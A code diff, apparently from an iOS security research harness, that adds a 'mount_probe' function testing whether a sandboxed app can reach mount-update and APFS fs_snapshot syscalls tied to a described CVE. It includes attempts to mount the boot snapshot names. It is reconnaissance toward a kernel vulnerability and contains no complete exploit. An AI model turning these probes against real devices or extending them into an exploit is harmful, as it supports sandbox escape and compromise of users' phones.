@@ -901,6 +901,93 @@ static void ave_open_preset(io_connect_t conn, const char *name,
     free(in); free(out);
 }
 
+// ===== CVE-2026-28951 reachability: mount/fs_snapshot probes =====
+// mount_common 18.7.9 fix: on MNT_UPDATE of a mount with MNT_SNAPSHOT
+// (0x40000000), force flags bits 0x200018 (NOSUID|NODEV|IGNORE_OWNERSHIP)
+// to the mount's existing values. Probe whether sandboxed app can reach
+// mount update / fs_snapshot ops at all.
+#define MNT_RDONLY_       0x00000001
+#define MNT_NOEXEC_       0x00000004
+#define MNT_NOSUID_       0x00000008
+#define MNT_NODEV_        0x00000010
+#define MNT_REMOVABLE_    0x00000200
+#define MNT_UPDATE_       0x00010000
+#define MNT_RELOAD_       0x00040000
+#define MNT_FORCE_        0x00080000
+#define MNT_DONTBROWSE_   0x00100000
+#define MNT_IGNORE_OWNERSHIP_ 0x00200000
+#define MNT_NOFOLLOW_     0x08000000
+#define MNT_SNAPSHOT_     0x40000000
+#define SYS_mount_        167
+#define SYS_fmount_       526
+#define SYS_fs_snapshot_  518
+#define SNAP_OP_CREATE_   0x01
+#define SNAP_OP_DELETE_   0x02
+#define SNAP_OP_RENAME_   0x03
+#define SNAP_OP_MOUNT_    0x04
+#define SNAP_OP_REVERT_   0x05
+#define SNAP_OP_ROOT_     0x06
+
+static void mount_probe(void)
+{
+    printf("[i] mnt: uid=%d euid=%d\n", getuid(), geteuid());
+    const char *paths[] = {"/", "/private/var", "/tmp", "/var", "/private/var/mobile"};
+    int upds[] = {
+        MNT_UPDATE_,
+        MNT_UPDATE_ | MNT_RDONLY_ | MNT_NOSUID_ | MNT_NODEV_,
+        MNT_UPDATE_ | MNT_RDONLY_ | MNT_NOSUID_ | MNT_NODEV_ | MNT_NOEXEC_ | MNT_IGNORE_OWNERSHIP_,
+        MNT_UPDATE_ | MNT_NOSUID_ | MNT_NODEV_ | MNT_RDONLY_ | MNT_SNAPSHOT_,
+    };
+    for (int p = 0; p < 5; p++) {
+        for (int f = 0; f < 4; f++) {
+            errno = 0;
+            int r = syscall(SYS_mount_, "apfs", paths[p], upds[f], NULL);
+            printf("[i] mnt: mount apfs %s upd fl=0x%x -> r=%d errno=%d\n",
+                   paths[p], upds[f], r, errno);
+        }
+    }
+    // fmount: mount on fd of a directory
+    int dfd = open("/tmp", O_RDONLY);
+    if (dfd >= 0) {
+        errno = 0;
+        int r = syscall(SYS_fmount_, "apfs", dfd, 0, NULL);
+        printf("[i] mnt: fmount apfs /tmp fd -> r=%d errno=%d\n", r, errno);
+        close(dfd);
+    }
+    // fs_snapshot probes: CREATE on /tmp dirfd, then MOUNT guesses
+    int tfd = open("/tmp", O_RDONLY);
+    int rfd = open("/", O_RDONLY);
+    if (tfd >= 0) {
+        errno = 0;
+        int r = syscall(SYS_fs_snapshot_, SNAP_OP_CREATE_, tfd, "avetsnap", NULL, NULL, 0);
+        printf("[i] snap: create /tmp/avetsnap -> r=%d errno=%d\n", r, errno);
+        errno = 0;
+        r = syscall(SYS_fs_snapshot_, 0x77, tfd, NULL, NULL, NULL, 0); // invalid op probe
+        printf("[i] snap: badop -> r=%d errno=%d\n", r, errno);
+        close(tfd);
+    }
+    if (rfd >= 0) {
+        errno = 0;
+        int r = syscall(SYS_fs_snapshot_, SNAP_OP_CREATE_, rfd, "avetsnap", NULL, NULL, 0);
+        printf("[i] snap: create /avetsnap -> r=%d errno=%d\n", r, errno);
+        // try mounting the well-known iOS boot snapshot name patterns
+        const char *snaps[] = {"com.apple.os.update-0123456789ABCDEF0123456789ABCDEF01234567",
+                               "com.apple.os.update-MSUPrepareUpdate",
+                               "avetsnap"};
+        char mntdir[256];
+        snprintf(mntdir, sizeof(mntdir), "%s/snapmnt", NSTemporaryDirectory().fileSystemRepresentation);
+        mkdir(mntdir, 0755);
+        for (int s = 0; s < 3; s++) {
+            errno = 0;
+            int r2 = syscall(SYS_fs_snapshot_, SNAP_OP_MOUNT_, rfd, snaps[s], mntdir, NULL,
+                             0x0830001d); // SNAPSHOT_MNT_VALIDMASK
+            printf("[i] snap: mount %s -> r=%d errno=%d\n", snaps[s], r2, errno);
+        }
+        close(rfd);
+    }
+    printf("[i] mnt: probes done\n");
+}
+
 static void ave_raw_probes(void)
 {
     io_connect_t conn = ave_open_uc();
@@ -1041,6 +1128,7 @@ static void cmsg_leak_test(void)
     printf("[i] AVETest: ipv6 28972 sweep starting\n");
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
         oursword_open_log();
+        mount_probe();
         ave_raw_probes();
         ipv6_recon();
         printf("[i] AVETest: ipv6 sweep finished\n");
